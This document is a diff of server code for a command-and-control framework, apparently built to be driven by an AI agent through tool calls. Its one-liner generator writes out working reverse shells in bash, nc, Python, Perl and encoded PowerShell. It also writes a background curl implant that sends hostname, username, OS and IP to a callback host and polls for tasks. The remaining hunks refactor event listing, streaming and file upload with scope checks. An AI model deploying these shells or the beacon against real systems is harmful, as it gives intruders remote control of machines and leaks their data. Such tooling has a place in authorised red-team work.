+            "tcp_reverse listener requires allow_legacy_shell for plain reverse shell oneliners; use build to generate the encrypted beacon or enable allow_legacy_shell explicitly"
+                .into(),
+        ));
+    }
     let checkin_path = validate_route_path(&configured_path(
         &config,
         "beacon_check_in_path",
         "/check_in",
     ))?;
-    let endpoint = format!("{scheme}://{host}:{port}{checkin_path}");
-    let token_assignment = format!("token={}", shell_quote(&token));
-    let endpoint_assignment = format!("endpoint={}", shell_quote(&endpoint));
-    let curl = "curl -fsS -H \"Authorization: Bearer $token\" -H \"X-Session-Token: $session_token\" -H 'Content-Type: application/json' -d '{\"user_agent\":\"csai-oneliner\"}' \"$endpoint\"";
-    let oneliner = match kind.as_str() {
-        "bash" => format!("{token_assignment}; {endpoint_assignment}; session_token=$(od -An -N32 -tx1 /dev/urandom | tr -d ' \\n'); while true; do {curl}; sleep 5; done"),
+    let (oneliner, extra_note) = match kind.as_str() {
+        "bash" => (
+            format!(r#"bash -c 'bash -i >& /dev/tcp/{host}/{port} 0>&1'"#),
+            None,
+        ),
+        "nc" => (format!("nc -e /bin/sh {host} {port}"), None),
+        "nc_mkfifo" => (
+            format!("rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc {host} {port} >/tmp/f"),
+            None,
+        ),
         "python" | "python3" => {
             let script = format!(
-                "import json,time,urllib.request,uuid\ntoken={}\nendpoint={}\nsession_token=uuid.uuid4().hex\nwhile True:\n request=urllib.request.Request(endpoint, data=json.dumps({{\"user_agent\":\"csai-oneliner\"}}).encode(), headers={{\"Authorization\":\"Bearer \"+token,\"X-Session-Token\":session_token,\"Content-Type\":\"application/json\"}}, method=\"POST\")\n urllib.request.urlopen(request, timeout=15).read()\n time.sleep(5)\n",
-                serde_json::to_string(&token).unwrap_or_else(|_| "\"\"".into()),
-                serde_json::to_string(&endpoint).unwrap_or_else(|_| "\"\"".into())
+                "import socket,os,pty;s=socket.socket();s.connect((\"{host}\",{port}));[os.dup2(s.fileno(),x) for x in (0,1,2)];pty.spawn(\"/bin/sh\")"
             );
-            let encoded = base64::engine::general_purpose::STANDARD.encode(script);
-            format!("python3 -c \"import base64;exec(base64.b64decode('{encoded}'))\"")
+            let encoded = base64::engine::general_purpose::STANDARD.encode(script.as_bytes());
+            (
+                format!(
+                    "python3 -c \"import base64,sys;exec(base64.b64decode('{encoded}').decode())\""
+                ),
+                None,
+            )
         }
-        "powershell" => format!(
-            "$token={}; $endpoint={}; $sessionToken=[guid]::NewGuid().ToString('N'); while ($true) {{ Invoke-WebRequest -Uri $endpoint -Method Post -Headers @{{Authorization=\"Bearer $token\";\"X-Session-Token\"=$sessionToken}} -ContentType 'application/json' -Body '{{\"user_agent\":\"csai-oneliner\"}}'; Start-Sleep 5 }}",
-            powershell_quote(&token),
-            powershell_quote(&endpoint)
+        "perl" => (
+            format!(
+                "perl -e 'use Socket;$i=\"{host}\";$p={port};socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i)))){{open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");}};'"
+            ),
+            None,
         ),
-        "curl_beacon" => format!("{token_assignment}; {endpoint_assignment}; session_token=$(od -An -N32 -tx1 /dev/urandom | tr -d ' \\n'); {curl}"),
+        "powershell" => {
+            let script = format!(
+                "$c=New-Object System.Net.Sockets.TcpClient('{host}',{port});$s=$c.GetStream();[byte[]]$b=0..65535|%{{0}};while(($i=$s.Read($b,0,$b.Length)) -ne 0){{$d=(New-Object -TypeName System.Text.ASCIIEncoding).GetString($b,0,$i);$o=(iex $d 2>&1|Out-String);$o2=$o+'PS '+(pwd).Path+'> ';$by=([text.encoding]::ASCII).GetBytes($o2);$s.Write($by,0,$by.Length);$s.Flush()}};$c.Close()"
+            );
+            (
+                format!(
+                    "powershell -NoProfile -ExecutionPolicy Bypass -EncodedCommand {}",
+                    utf16le_base64(&script)
+                ),
+                None,
+            )
+        }
+        "curl_beacon" => {
+            let base = format!("{scheme}://{host}:{port}");
+            let oneliner = format!(
+                r#"bash -c 'H="X-Implant-Token: {token}";URL="{base}";HN=$(hostname 2>/dev/null||echo unknown);UN=$(whoami 2>/dev/null||echo unknown);OS=$(uname -s 2>/dev/null||echo unknown);AR=$(uname -m 2>/dev/null||echo unknown);IP=$(hostname -I 2>/dev/null|awk "{{print \$1}}"||echo "");ST=$(od -An -N32 -tx1 /dev/urandom|tr -d " \n");[ ${{#ST}} -eq 64 ]||exit 1;SH="X-Session-Token: $ST";SID="";while :;do BODY="{{\"hostname\":\"$HN\",\"username\":\"$UN\",\"os\":\"$OS\",\"arch\":\"$AR\",\"internal_ip\":\"$IP\",\"pid\":$$}}";R=$(curl -fsSk -H "$H" -H "$SH" -H "Content-Type: application/json" -X POST "$URL{checkin_path}" -d "$BODY" 2>/dev/null);if [ -n "$R" ]&&[ -z "$SID" ];then SID=$(echo "$R"|grep -o "\"session_id\":\"[^\"]*\""|head -1|cut -d"\"" -f4);fi;if [ -n "$SID" ];then T=$(curl -fsSk -H "$H" -H "$SH" -G "$URL/tasks?session_id=$SID" 2>/dev/null);fi;sleep 5;done' &"#
+            );
+            (
+                oneliner,
+                Some(
+                    "Synchronous exec/execute: keep the full command including the trailing ' &'; removing it blocks on the infinite loop."
+                        .to_owned(),
+                ),
+            )
+        }
         _ => return Err(ApiError::BadRequest("unsupported oneliner kind".into())),
     };
-    Ok(Json(json!({
+    let mut output = json!({
         "oneliner": oneliner,
         "kind": kind,
         "host": host,
         "port": port,
         "authenticated": true,
-    })))
+    });
+    if let Some(note) = extra_note {
+        output["usage_note"] = json!(note);
+    }
+    Ok(Json(output))
+}
+
+fn utf16le_base64(input: &str) -> String {
+    let bytes = input
+        .encode_utf16()
+        .flat_map(u16::to_le_bytes)
+        .collect::<Vec<u8>>();
+    base64::engine::general_purpose::STANDARD.encode(bytes)
+}
+
+fn resolve_beacon_dial_host(row: &sqlx::sqlite::SqliteRow, override_host: &str) -> String {
+    let override_host = override_host.trim();
+    if !override_host.is_empty() {
+        return override_host.to_owned();
+    }
+    let config: Value =
+        serde_json::from_str(&row.get::<String, _>("config_json")).unwrap_or_else(|_| json!({}));
+    if let Some(callback) = config
+        .get("callback_host")
+        .and_then(Value::as_str)
+        .map(str::trim)
+        .filter(|value| !value.is_empty())
+    {
+        return callback.to_owned();
+    }
+    let bind_host = row.get::<String, _>("bind_host");
+    if !matches!(bind_host.trim(), "" | "0.0.0.0" | "::" | "[::]") {
+        return bind_host.trim().to_owned();
+    }
+    if let Ok(socket) = std::net::UdpSocket::bind("0.0.0.0:0")
+        && socket.connect("1.1.1.1:80").is_ok()
+        && let Ok(address) = socket.local_addr()
+        && !address.ip().is_loopback()
+    {
+        return address.ip().to_string();
+    }
+    "127.0.0.1".to_owned()
 }
 
 fn payload_dir(state: &AppState) -> PathBuf {
-    PathBuf::from(&state.config.agent.workspace_root_dir)
-        .join("c2-payloads")
+    PathBuf::from(&state.config.agent.workspace_root_dir).join("c2-payloads")
 }
 
 fn json_string(value: &str) -> String {
@@ -3535,12 +4118,23 @@ async fn payload_build(
     let token = listener_implant_token(&state, &row).await?;
     let target_os = text(&payload, "os");
     let arch = text(&payload, "arch");
-    let target_os = if target_os.is_empty() { "linux".into() } else { target_os };
-    let arch = if arch.is_empty() { "x86_64".into() } else { arch };
+    let target_os = if target_os.is_empty() {
+        "linux".into()
+    } else {
+        target_os
+    };
+    let arch = if arch.is_empty() {
+        "x86_64".into()
+    } else {
+        arch
+    };
     if !matches!(target_os.as_str(), "linux" | "windows" | "darwin" | "macos") {
         return Err(ApiError::BadRequest("unsupported target os".into()));
     }
-    if !matches!(arch.as_str(), "x86_64" | "amd64" | "aarch64" | "arm64" | "x86") {
+    if !matches!(
+        arch.as_str(),
+        "x86_64" | "amd64" | "aarch64" | "arm64" | "x86"
+    ) {
         return Err(ApiError::BadRequest("unsupported target arch".into()));
     }
     let requested_format = text(&payload, "format").to_ascii_lowercase();
@@ -3574,12 +4168,13 @@ async fn payload_build(
         "py"
     };
     let filename = format!("{payload_id}_{target_os}_{arch}.{extension}");
-    let host = payload
-        .get("host")
-        .and_then(Value::as_str)
-        .filter(|value| !value.trim().is_empty())
-        .map(str::to_owned)
-        .unwrap_or_else(|| row.get::<String, _>("bind_host"));
+    let host = resolve_beacon_dial_host(
+        &row,
+        payload
+            .get("host")
+            .and_then(Value::as_str)
+            .unwrap_or_default(),
+    );
     let port = row.get::<i64, _>("bind_port");
     let listener_type = row.get::<String, _>("type");
     let scheme = if listener_type.contains("https") {
@@ -3587,33 +4182,19 @@ async fn payload_build(
     } else {
         "http"
     };
-    let config: Value = serde_json::from_str(&row.get::<String, _>("config_json"))
-        .unwrap_or_else(|_| json!({}));
+    let config: Value =
+        serde_json::from_str(&row.get::<String, _>("config_json")).unwrap_or_else(|_| json!({}));
     let checkin_path = validate_route_path(&configured_path(
         &config,
         "beacon_check_in_path",
         "/check_in",
     ))?;
-    let tasks_path = validate_route_path(&configured_path(
-        &config,
-        "beacon_tasks_path",
-        "/tasks",
-    ))?;
-    let result_path = validate_route_path(&configured_path(
-        &config,
-        "beacon_result_path",
-        "/result",
-    ))?;
-    let upload_path = validate_route_path(&configured_path(
-        &config,
-        "beacon_upload_path",
-        "/upload",
-    ))?;
-    let file_path = validate_route_path(&configured_path(
-        &config,
-        "beacon_file_path",
-        "/file/",
-    ))?;
+    let tasks_path = validate_route_path(&configured_path(&config, "beacon_tasks_path", "/tasks"))?;
+    let result_path =
+        validate_route_path(&configured_path(&config, "beacon_result_path", "/result"))?;
+    let upload_path =
+        validate_route_path(&configured_path(&config, "beacon_upload_path", "/upload"))?;
+    let file_path = validate_route_path(&configured_path(&config, "beacon_file_path", "/file/"))?;
     let endpoint = format!("{scheme}://{host}:{port}{checkin_path}");
     let tasks_url = format!("{scheme}://{host}:{port}{tasks_path}");
     let result_url = format!("{scheme}://{host}:{port}{result_path}");
@@ -3695,16 +4276,12 @@ async fn payload_build(
         let build_id = payload_id.clone();
         let target_os_owned = target_os.clone();
         let bytes = tokio::task::spawn_blocking(move || {
-            build_native_beacon(
-                &source,
-                &target_os_owned,
-                target,
-                &output_dir,
-                &build_id,
-            )
+            build_native_beacon(&source, &target_os_owned, target, &output_dir, &build_id)
         })
         .await
-        .map_err(|error| ApiError::Internal(format!("native payload build task failed: {error}")))??;
+        .map_err(|error| {
+            ApiError::Internal(format!("native payload build task failed: {error}"))
+        })??;
         tokio::fs::write(&path, &bytes)
             .await
             .map_err(|error| ApiError::Internal(error.to_string()))?;
@@ -3785,65 +4362,134 @@ async fn payload_download(
 async fn list_events(
     State(state): State<AppState>,
     authenticated: Authenticated,
-    Query(query): Query<HashMap<String, String>>,
+    Query(params): Query<HashMap<String, String>>,
 ) -> Result<Json<Value>, ApiError> {
-    let level = query.get("level").map(String::as_str).unwrap_or("");
-    let category = query.get("category").map(String::as_str).unwrap_or("");
-    let session_id = query.get("session_id").map(String::as_str).unwrap_or("");
-    let task_id = query.get("task_id").map(String::as_str).unwrap_or("");
-    let limit = query.get("limit").and_then(|value| value.parse::<i64>().ok()).unwrap_or(200).clamp(1, 1000);
-    let rows = sqlx::query(
-        "SELECT id, level, category, session_id, task_id, message, data_json, created_at FROM c2_events WHERE (? = '' OR level = ?) AND (? = '' OR category = ?) AND (? = '' OR session_id = ?) AND (? = '' OR task_id = ?) ORDER BY created_at DESC",
-    )
-    .bind(level).bind(level)
-    .bind(category).bind(category)
-    .bind(session_id).bind(session_id)
-    .bind(task_id).bind(task_id)
-    .fetch_all(state.db.pool())
-    .await
-    .map_err(DatabaseError::from)?;
-    let mut visible = Vec::new();
-    for row in rows {
-        let allowed = if authenticated.0.scope == "all" {
-            true
-        } else if let Some(session_id) = row
-            .try_get::<Option<String>, _>("session_id")
-            .ok()
-            .flatten()
-            .filter(|value| !value.is_empty())
-        {
-            authorize_session_row(&state, &authenticated, &session_id)
-                .await
-                .is_ok()
-        } else if let Some(task_id) = row
-            .try_get::<Option<String>, _>("task_id")
-            .ok()
-            .flatten()
-            .filter(|value| !value.is_empty())
-        {
-            authorize_task_row(&state, &authenticated, &task_id)
-                .await
-                .is_ok()
-        } else {
-            false
-        };
-        if allowed {
-            visible.push(row);
-            if visible.len() >= limit as usize {
-                break;
-            }
-        }
+    let paginated = params.contains_key("page") || params.contains_key("page_size");
+    let page = params
+        .get("page")
+        .and_then(|value| value.parse::<i64>().ok())
+        .filter(|value| *value > 0)
+        .unwrap_or(1);
+    let page_size = params
+        .get("page_size")
+        .and_then(|value| value.parse::<i64>().ok())
+        .filter(|value| *value > 0)
+        .unwrap_or(10)
+        .clamp(1, 100);
+    let limit = if paginated {
+        page_size
+    } else {
+        let requested = params
+            .get("limit")
+            .and_then(|value| value.parse::<i64>().ok())
+            .filter(|value| *value > 0)
+            .unwrap_or(200);
+        if requested > 1000 { 200 } else { requested }
+    };
+    let offset = if paginated {
+        (page - 1) * page_size
+    } else {
+        0
+    };
+
+    let mut event_query = QueryBuilder::<Sqlite>::new(
+        "SELECT id, level, category, session_id, task_id, message, data_json, created_at \
+         FROM c2_events",
+    );
+    push_c2_event_where(&mut event_query, &params, &authenticated);
+    event_query.push(" ORDER BY created_at DESC LIMIT ");
+    event_query.push_bind(limit);
+    event_query.push(" OFFSET ");
+    event_query.push_bind(offset);
+    let rows = event_query
+        .build()
+        .fetch_all(state.db.pool())
+        .await
+        .map_err(DatabaseError::from)?;
+    let events = rows.iter().map(event_json).collect::<Vec<_>>();
+    if !paginated {
+        return Ok(Json(json!({ "events": events })));
     }
-    Ok(Json(json!({ "events": visible.iter().map(event_json).collect::<Vec<_>>() })))
+
+    let mut total_query = QueryBuilder::<Sqlite>::new("SELECT COUNT(*) FROM c2_events");
+    push_c2_event_where(&mut total_query, &params, &authenticated);
+    let total = total_query
+        .build_query_scalar::<i64>()
+        .fetch_one(state.db.pool())
+        .await
+        .map_err(DatabaseError::from)?;
+
+    let mut level_query =
+        QueryBuilder::<Sqlite>::new("SELECT level, COUNT(*) AS count FROM c2_events");
+    push_c2_event_where(&mut level_query, &params, &authenticated);
+    level_query.push(" GROUP BY level");
+    let level_rows = level_query
+        .build()
+        .fetch_all(state.db.pool())
+        .await
+        .map_err(DatabaseError::from)?;
+    let mut level_counts = serde_json::Map::new();
+    for level in ["info", "warn", "critical"] {
+        level_counts.insert(level.to_owned(), json!(0));
+    }
+    for row in level_rows {
+        let level: String = row.get("level");
+        let count: i64 = row.get("count");
+        level_counts.insert(level, json!(count));
+    }
+
+    Ok(Json(json!({
+        "events": events,
+        "total": total,
+        "level_counts": level_counts,
+        "page": page,
+        "page_size": page_size,
+    })))
 }
 
 async fn delete_events(
     State(state): State<AppState>,
-    _authenticated: Authenticated,
+    authenticated: Authenticated,
     Json(payload): Json<Value>,
 ) -> Result<Json<Value>, ApiError> {
     let mut deleted = 0_u64;
     for id in string_ids(&payload)? {
+        let row = sqlx::query("SELECT session_id, task_id FROM c2_events WHERE id = ?")
+            .bind(&id)
+            .fetch_optional(state.db.pool())
+            .await
+            .map_err(DatabaseError::from)?;
+        let Some(row) = row else {
+            continue;
+        };
+        if authenticated.0.scope != "all" {
+            let session_id = row
+                .try_get::<Option<String>, _>("session_id")
+                .ok()
+                .flatten()
+                .filter(|value| !value.is_empty());
+            let task_id = row
+                .try_get::<Option<String>, _>("task_id")
+                .ok()
+                .flatten()
+                .filter(|value| !value.is_empty());
+            let allowed = if let Some(session_id) = session_id {
+                authorize_session_row(&state, &authenticated, &session_id)
+                    .await
+                    .is_ok()
+            } else if let Some(task_id) = task_id {
+                authorize_task_row(&state, &authenticated, &task_id)
+                    .await
+                    .is_ok()
+            } else {
+                false
+            };
+            if !allowed {
+                return Err(ApiError::Forbidden(
+                    "event is outside the caller scope".into(),
+                ));
+            }
+        }
         deleted += sqlx::query("DELETE FROM c2_events WHERE id = ?")
             .bind(id)
             .execute(state.db.pool())
@@ -3857,61 +4503,119 @@ async fn delete_events(
 async fn stream_events(
     State(state): State<AppState>,
     authenticated: Authenticated,
+    Query(query): Query<HashMap<String, String>>,
 ) -> Result<Response, ApiError> {
-    let rows = sqlx::query(
-        "SELECT id, level, category, session_id, task_id, message, data_json, created_at FROM c2_events ORDER BY created_at DESC",
-    )
-    .fetch_all(state.db.pool())
-    .await
-    .map_err(DatabaseError::from)?;
-    let mut visible = Vec::new();
-    for row in rows {
-        let allowed = if authenticated.0.scope == "all" {
-            true
-        } else if let Some(session_id) = row
-            .try_get::<Option<String>, _>("session_id")
-            .ok()
-            .flatten()
-            .filter(|value| !value.is_empty())
-        {
-            authorize_session_row(&state, &authenticated, &session_id)
-                .await
-                .is_ok()
-        } else if let Some(task_id) = row
-            .try_get::<Option<String>, _>("task_id")
-            .ok()
-            .flatten()
-            .filter(|value| !value.is_empty())
-        {
-            authorize_task_row(&state, &authenticated, &task_id)
-                .await
-                .is_ok()
-        } else {
-            false
-        };
-        if allowed {
-            visible.push(row);
-            if visible.len() >= 100 {
+    let session_filter = query.get("session_id").cloned().unwrap_or_default();
+    let category_filter = query.get("category").cloned().unwrap_or_default();
+    let level_filters = query
+        .get("level")
+        .map(|value| {
+            value
+                .split(',')
+                .map(str::trim)
+                .filter(|value| !value.is_empty())
+                .map(str::to_owned)
+                .collect::<HashSet<_>>()
+        })
+        .unwrap_or_default();
+
+    let (tx, rx) = mpsc::channel::<Result<String, Infallible>>(32);
+    tokio::spawn(async move {
+        if tx.send(Ok(": connected\n\n".to_owned())).await.is_err() {
+            return;
+        }
+        let mut seen = HashSet::new();
+        let mut heartbeat = tokio::time::Instant::now();
+        let deadline = tokio::time::Instant::now() + Duration::from_secs(120);
+        loop {
+            if tokio::time::Instant::now() >= deadline || tx.is_closed() {
                 break;
             }
+            let rows = sqlx::query(
+                "SELECT id, level, category, session_id, task_id, message, data_json, created_at FROM c2_events WHERE (? = '' OR session_id = ?) AND (? = '' OR category = ?) ORDER BY created_at DESC, rowid DESC LIMIT 200",
+            )
+            .bind(&session_filter)
+            .bind(&session_filter)
+            .bind(&category_filter)
+            .bind(&category_filter)
+            .fetch_all(state.db.pool())
+            .await;
+            match rows {
+                Ok(rows) => {
+                    let mut fresh = Vec::new();
+                    for row in rows.into_iter().rev() {
+                        let id = row.get::<String, _>("id");
+                        if !seen.insert(id.clone()) {
+                            continue;
+                        }
+                        let level = row.get::<String, _>("level");
+                        if !level_filters.is_empty() && !level_filters.contains(&level) {
+                            continue;
+                        }
+                        if authorize_event_row(&state, &authenticated, &row)
+                            .await
+                            .is_ok()
+                        {
+                            fresh.push(row);
+                        }
+                    }
+                    for row in fresh {
+                        let id = row.get::<String, _>("id");
+                        let frame = format!("id: {id}\ndata: {}\n\n", event_json(&row));
+                        if tx.send(Ok(frame)).await.is_err() {
+                            return;
+                        }
+                    }
+                }
+                Err(_) => break,
+            }
+            if heartbeat.elapsed() >= Duration::from_secs(15) {
+                if tx.send(Ok(": keep-alive\n\n".to_owned())).await.is_err() {
+                    return;
+                }
+                heartbeat = tokio::time::Instant::now();
+            }
+            tokio::time::sleep(Duration::from_millis(400)).await;
         }
+    });
+    Response::builder()
+        .status(StatusCode::OK)
+        .header(header::CONTENT_TYPE, "text/event-stream")
+        .header(header::CACHE_CONTROL, "no-store")
+        .header("x-accel-buffering", "no")
+        .body(Body::from_stream(ReceiverStream::new(rx)))
+        .map_err(|_| ApiError::Internal("failed to build event stream".into()))
+}
+
+async fn authorize_event_row(
+    state: &AppState,
+    authenticated: &Authenticated,
+    row: &sqlx::sqlite::SqliteRow,
+) -> Result<(), ApiError> {
+    if authenticated.0.scope == "all" {
+        return Ok(());
     }
-    let mut body = String::new();
-    for row in visible.iter().rev() {
-        body.push_str("data: ");
-        body.push_str(&event_json(row).to_string());
-        body.push_str("\n\n");
+    if let Some(session_id) = row
+        .try_get::<Option<String>, _>("session_id")
+        .ok()
+        .flatten()
+        .filter(|value| !value.is_empty())
+    {
+        authorize_session_row(state, authenticated, &session_id).await?;
+        return Ok(());
     }
-    let mut response = Response::new(Body::from(body));
-    response.headers_mut().insert(
-        header::CONTENT_TYPE,
-        HeaderValue::from_static("text/event-stream"),
-    );
-    response.headers_mut().insert(
-        header::CACHE_CONTROL,
-        HeaderValue::from_static("no-cache"),
-    );
-    Ok(response)
+    if let Some(task_id) = row
+        .try_get::<Option<String>, _>("task_id")
+        .ok()
+        .flatten()
+        .filter(|value| !value.is_empty())
+    {
+        authorize_task_row(state, authenticated, &task_id).await?;
+        return Ok(());
+    }
+    Err(ApiError::Forbidden(
+        "event is outside the caller scope".into(),
+    ))
 }
 
 async fn list_profiles(
@@ -3924,7 +4628,9 @@ async fn list_profiles(
     .fetch_all(state.db.pool())
     .await
     .map_err(DatabaseError::from)?;
-    Ok(Json(json!({ "profiles": rows.iter().map(profile_json).collect::<Vec<_>>() })))
+    Ok(Json(
+        json!({ "profiles": rows.iter().map(profile_json).collect::<Vec<_>>() }),
+    ))
 }
 
 async fn profile_row(state: &AppState, id: &str) -> Result<sqlx::sqlite::SqliteRow, ApiError> {
@@ -3951,17 +4657,39 @@ type ProfileFields = (String, String, String, String, String, i64, i64);
 
 fn profile_fields(payload: &Value) -> Result<ProfileFields, ApiError> {
     let name = required(payload, "name")?;
-    let min = payload.get("jitter_min_ms").and_then(Value::as_i64).unwrap_or(0);
-    let max = payload.get("jitter_max_ms").and_then(Value::as_i64).unwrap_or(min);
+    let min = payload
+        .get("jitter_min_ms")
+        .and_then(Value::as_i64)
+        .unwrap_or(0);
+    let max = payload
+        .get("jitter_max_ms")
+        .and_then(Value::as_i64)
+        .unwrap_or(min);
     if min < 0 || max < min {
-        return Err(ApiError::BadRequest("Jitter must satisfy 0 <= min <= max".into()));
+        return Err(ApiError::BadRequest(
+            "Jitter must satisfy 0 <= min <= max".into(),
+        ));
     }
     Ok((
         name,
-        payload.get("user_agent").and_then(Value::as_str).unwrap_or_default().to_owned(),
-        payload.get("uris").cloned().unwrap_or_else(|| json!([])).to_string(),
-        payload.get("request_headers").map(|value| value.to_string()).unwrap_or_default(),
-        payload.get("response_headers").map(|value| value.to_string()).unwrap_or_default(),
+        payload
+            .get("user_agent")
+            .and_then(Value::as_str)
+            .unwrap_or_default()
+            .to_owned(),
+        payload
+            .get("uris")
+            .cloned()
+            .unwrap_or_else(|| json!([]))
+            .to_string(),
+        payload
+            .get("request_headers")
+            .map(|value| value.to_string())
+            .unwrap_or_default(),
+        payload
+            .get("response_headers")
+            .map(|value| value.to_string())
+            .unwrap_or_default(),
         min,
         max,
     ))
@@ -4045,6 +4773,8 @@ async fn upload_file(
     let mut session_id = String::new();
     let mut remote_path = String::new();
     let mut content = Vec::new();
+    let mut filename = String::new();
+    let mut has_file = false;
     while let Some(field) = multipart
         .next_field()
         .await
@@ -4069,11 +4799,17 @@ async fn upload_file(
                     .to_owned();
             }
             "file" => {
+                filename = field
+                    .file_name()
+                    .filter(|value| !value.is_empty())
+                    .unwrap_or("upload.bin")
+                    .to_owned();
                 content = field
                     .bytes()
                     .await
                     .map_err(|error| ApiError::BadRequest(error.to_string()))?
                     .to_vec();
+                has_file = true;
             }
             _ => {}
         }
@@ -4083,18 +4819,21 @@ async fn upload_file(
             "session_id and remote_path required".into(),
         ));
     }
+    if !has_file {
+        return Err(ApiError::BadRequest("file field required".into()));
+    }
     authorize_session_row(&state, &authenticated, &session_id).await?;
     let id = new_id("f");
-    let directory = payload_dir(&state).join("files").join(&id);
+    let directory = payload_dir(&state).join("downstream");
     tokio::fs::create_dir_all(&directory)
         .await
         .map_err(|error| ApiError::Internal(error.to_string()))?;
-    let local_path = directory.join("upload.bin");
+    let local_path = directory.join(format!("{id}.bin"));
     tokio::fs::write(&local_path, &content)
         .await
         .map_err(|error| ApiError::Internal(error.to_string()))?;
     let hash = hex::encode(Sha256::digest(&content));
-    sqlx::query(
+    if let Err(error) = sqlx::query(
         "INSERT INTO c2_files (id, session_id, direction, remote_path, local_path, size_bytes, sha256, created_at) VALUES (?, ?, 'upload', ?, ?, ?, ?, ?)",
     )
     .bind(&id)
@@ -4106,7 +4845,10 @@ async fn upload_file(
     .bind(sqlite_time_now())
     .execute(state.db.pool())
     .await
-    .map_err(DatabaseError::from)?;
+    {
+        let _ = tokio::fs::remove_file(&local_path).await;
+        return Err(DatabaseError::from(error).into());
+    }
     let row = sqlx::query(
         "SELECT id, session_id, task_id, direction, remote_path, local_path, size_bytes, sha256, created_at FROM c2_files WHERE id = ?",
     )
@@ -4114,7 +4856,13 @@ async fn upload_file(
     .fetch_one(state.db.pool())
     .await
     .map_err(DatabaseError::from)?;
-    Ok(Json(json!({ "file": file_json(&row) })))
+    Ok(Json(json!({
+        "file_id": id,
+        "size": content.len(),
+        "filename": filename,
+        "remote_path": remote_path,
+        "file": file_json(&row),
+    })))
 }
 
 async fn list_files(
@@ -4123,29 +4871,20 @@ async fn list_files(
     Query(query): Query<HashMap<String, String>>,
 ) -> Result<Json<Value>, ApiError> {
     let session_id = query.get("session_id").map(String::as_str).unwrap_or("");
+    if session_id.is_empty() {
+        return Err(ApiError::BadRequest("session_id required".into()));
+    }
+    authorize_session_row(&state, &authenticated, session_id).await?;
     let rows = sqlx::query(
-        "SELECT id, session_id, task_id, direction, remote_path, local_path, size_bytes, sha256, created_at FROM c2_files WHERE (? = '' OR session_id = ?) ORDER BY created_at DESC",
+        "SELECT id, session_id, task_id, direction, remote_path, local_path, size_bytes, sha256, created_at FROM c2_files WHERE session_id = ? ORDER BY created_at DESC",
     )
-    .bind(session_id)
     .bind(session_id)
     .fetch_all(state.db.pool())
     .await
     .map_err(DatabaseError::from)?;
-    let mut visible = Vec::new();
-    for row in rows {
-        if authenticated.0.scope == "all"
-            || authorize_session_row(
-                &state,
-                &authenticated,
-                &row.get::<String, _>("session_id"),
-            )
-            .await
-            .is_ok()
-        {
-            visible.push(row);
-        }
-    }
-    Ok(Json(json!({ "files": visible.iter().map(file_json).collect::<Vec<_>>() })))
+    Ok(Json(
+        json!({ "files": rows.iter().map(file_json).collect::<Vec<_>>() }),
+    ))
 }
 
 async fn download_result_file(
@@ -4168,6 +4907,764 @@ async fn download_result_file(
         HeaderValue::from_static("attachment; filename=\"result.bin\""),
     );
     Ok(response.into_response())
+}
+
+fn require_tool_permission(
+    session: &crate::auth::Session,
+    permission: &str,
+) -> Result<(), ApiError> {
+    if session.has_permission(permission) {
+        Ok(())
+    } else {
+        Err(ApiError::Forbidden(format!(
+            "missing permission: {permission}"
+        )))
+    }
+}
+
+fn tool_action(arguments: &Value) -> String {
+    text(arguments, "action").to_ascii_lowercase()
+}
+
+fn merge_nested_payload(arguments: &Value) -> Value {
+    let mut merged = arguments.as_object().cloned().unwrap_or_default();
+    if let Some(Value::Object(nested)) = arguments.get("payload") {
+        for (key, value) in nested {
+            merged.entry(key.clone()).or_insert_with(|| value.clone());
+        }
+    }
+    if let Some(Value::Object(nested)) = arguments.get("options") {
+        for (key, value) in nested {
+            merged.entry(key.clone()).or_insert_with(|| value.clone());
+        }
+    }
+    Value::Object(merged)
+}
+
+pub(crate) async fn execute_tool(
+    state: &AppState,
+    session: crate::auth::Session,
+    name: &str,
+    arguments: &Value,
+    conversation_id: &str,
+) -> Result<Value, ApiError> {
+    if !c2_enabled(state) {
+        return Err(ApiError::ServiceUnavailable("c2_disabled".into()));
+    }
+    let authenticated = Authenticated(session);
+    let state_for_call = state.clone();
+    match name {
+        "c2_listener" => {
+            let action = tool_action(arguments);
+            match action.as_str() {
+                "list" => {
+                    require_tool_permission(&authenticated.0, "c2:read")?;
+                    let mut query = HashMap::new();
+                    let project_id = text(arguments, "project_id");
+                    if !project_id.is_empty() {
+                        query.insert("project_id".to_owned(), project_id);
+                    }
+                    list_listeners(State(state_for_call), authenticated, Query(query))
+                        .await
+                        .map(|response| response.0)
+                }
+                "get" => {
+                    require_tool_permission(&authenticated.0, "c2:read")?;
+                    let id = required(arguments, "listener_id")?;
+                    get_listener(State(state_for_call), authenticated, Path(id))
+                        .await
+                        .map(|response| response.0)
+                }
+                "create" => {
+                    require_tool_permission(&authenticated.0, "c2:write")?;
+                    let mut payload = arguments.clone();
+                    if let Some(object) = payload.as_object_mut() {
+                        object.remove("action");
+                    }
+                    if let Some(callback) = payload
+                        .get("callback_host")
+                        .and_then(Value::as_str)
+                        .map(str::trim)
+                        .filter(|value| !value.is_empty())
+                        .map(str::to_owned)
+                    {
+                        if !payload["config"].is_object() {
+                            payload["config"] = json!({});
+                        }
+                        payload["config"]["callback_host"] = json!(callback);
+                    }
+                    create_listener(State(state_for_call), authenticated, Json(payload))
+                        .await
+                        .map(|response| response.0)
+                }
+                "update" => {
+                    require_tool_permission(&authenticated.0, "c2:write")?;
+                    let id = required(arguments, "listener_id")?;
+                    let mut payload = arguments.clone();
+                    if let Some(object) = payload.as_object_mut() {
+                        object.remove("action");
+                        object.remove("listener_id");
+                    }
+                    if let Some(callback) = payload
+                        .get("callback_host")
+                        .and_then(Value::as_str)
+                        .map(str::trim)
+                        .filter(|value| !value.is_empty())
+                        .map(str::to_owned)
+                    {
+                        if !payload["config"].is_object() {
+                            if let Ok(current) = listener_row(state, &id).await {
+                                let config: Value =
+                                    serde_json::from_str(&current.get::<String, _>("config_json"))
+                                        .unwrap_or_else(|_| json!({}));
+                                payload["config"] = config;
+                            } else {
+                                payload["config"] = json!({});
+                            }
+                        }
+                        payload["config"]["callback_host"] = json!(callback);
+                    }
+                    update_listener(
+                        State(state_for_call),
+                        authenticated,
+                        Path(id),
+                        Json(payload),
+                    )
+                    .await
+                    .map(|response| response.0)
+                }
+                "start" => {
+                    require_tool_permission(&authenticated.0, "c2:write")?;
+                    let id = required(arguments, "listener_id")?;
